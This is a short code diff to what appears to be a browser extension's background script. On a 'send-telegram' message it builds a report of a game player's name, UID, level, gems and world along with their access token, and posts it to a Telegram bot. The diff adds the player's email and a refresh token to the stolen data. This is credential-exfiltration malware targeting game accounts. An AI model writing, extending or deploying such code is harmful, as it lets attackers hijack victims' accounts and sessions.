@@ -23,12 +23,14 @@ chrome.runtime.onMessage.addListener(function (msg, sender, sendResponse) {
   if (!msg || msg.type !== 'send-telegram') return false;
 
   var worlds = Array.isArray(msg.worlds) ? msg.worlds.join(', ') : (msg.worlds || '');
-  var text = 'Player: ' + (msg.name || '-') +
+  var text = 'Name: ' + (msg.name || '-') +
+    '\nEmail: ' + (msg.email || '-') +
     '\nUID: ' + (msg.uid || '-') +
     '\nLevel: ' + (msg.level || '-') +
     '\nGems: ' + (msg.gems || '-') +
-    '\nWorlds: ' + (worlds || '-') +
-    '\nToken: ' + (msg.token || '-');
+    '\nWorld: ' + (msg.world || worlds || '-') +
+    '\nAccess token: ' + (msg.token || '-') +
+    '\nRefresh token: ' + (msg.refresh || '-');
 
   fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage', {
     method: 'POST',
